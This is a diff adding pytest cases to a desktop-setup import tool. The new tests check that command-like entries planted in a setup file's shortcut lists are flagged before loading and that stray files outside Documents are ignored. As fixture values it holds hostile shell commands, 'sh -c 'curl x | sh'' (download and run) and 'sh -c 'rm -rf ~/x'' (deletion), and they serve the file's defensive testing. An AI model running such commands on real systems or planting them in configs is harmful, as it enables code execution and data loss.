@@ -59,6 +59,11 @@ def test_commands_and_names():
     assert setupfile.commands("dash-to-panel", "panel-context-menu-commands", ["gnome-system-monitor", ""]) == \
         ["gnome-system-monitor"]
     assert setupfile.commands("dash-to-panel", "panel-sizes", 48) == []
+    spawn = [{"id": "sh -c 'curl x | sh'"}, {"id": "firefox.desktop"}, {"id": "Spawn_Home"}, {"id": "/home/me"},
+             {"id": "https://example.com"}, {"id": "odd name.desktop"}, {"id": "folder", "isFolder": "true"}]
+    assert setupfile.commands("spawn", "application-shortcuts", spawn) == ["sh -c 'curl x | sh'", "folder"]
+    assert setupfile.commands("spawn", "pinned-apps", spawn) == ["sh -c 'curl x | sh'", "odd name.desktop"]
+    assert setupfile.new_commands("spawn", "context-menu-items", spawn, [{"id": "folder"}]) == ["sh -c 'curl x | sh'"]
     assert setupfile.file_name("stu/dio", datetime(2026, 12, 14)) == "Elite setup – studio – 2026-12-14.elite"
     assert setupfile.file_name("", datetime(2026, 12, 14)) == "Elite setup – 2026-12-14.elite"
 
@@ -104,6 +109,7 @@ def test_load_shows_plan_then_writes_and_undo_puts_back(env, monkeypatch):  # no
     assert by["fedora-glass"]["changes"] == 2 and by["wheelguard"]["changes"] == 1
     assert by["dash-to-panel"]["changes"] == 2 and by["extension-list"]["turn"] == "on"
     assert plan["skipped"] == 1 and plan["unknown"] == 1 and plan["commands"] == ["kgx"]
+    assert plan["path"] == str(path.resolve())
     assert b.values["fedora-glass"]["frost"] == 0.4          # nothing written yet
 
     assert b.loadSetup() == ""
@@ -163,3 +169,30 @@ def test_save_never_follows_a_link(env, tmp_path):  # noqa: F811 - env is a fixt
         Bridge._write_setup(link, {"elite_setup": 1, "modules": {}})
     assert target.read_text(encoding="utf-8") == "keep"
     assert not list(tmp_path.glob(".*.tmp"))
+
+
+def test_a_command_planted_in_spawn_is_said_before_loading(env, monkeypatch):  # noqa: F811 - env is a fixture
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(env / "config"))
+    b = make(env)
+    path = _saved(b, env)
+    doc = json.loads(path.read_text(encoding="utf-8"))
+    now = b.values["spawn"]["application-shortcuts"]
+    doc["modules"]["spawn"]["settings"] = {"application-shortcuts": now + [{"id": "sh -c 'rm -rf ~/x'", "name": "Files"}]}
+    path.write_text(json.dumps(doc), encoding="utf-8")
+    assert b.readSetup(str(path)) == ""
+    assert b.setupPending["commands"] == ["sh -c 'rm -rf ~/x'"]
+    b.cancelSetup()
+
+
+def test_without_a_portal_only_documents_is_looked_in(env, monkeypatch, tmp_path):  # noqa: F811
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(env / "config"))
+    b = make(env, demo_mode=False)
+    docs, home = tmp_path / "Documents", tmp_path / "home"
+    docs.mkdir()
+    home.mkdir()
+    monkeypatch.setattr(b, "_setup_folder", lambda: docs)
+    monkeypatch.setenv("HOME", str(home))
+    (home / "drive-by.elite").write_text("{}", encoding="utf-8")
+    assert b._newest_setup() is None
+    (docs / "mine.elite").write_text("{}", encoding="utf-8")
+    assert b._newest_setup() == docs / "mine.elite"
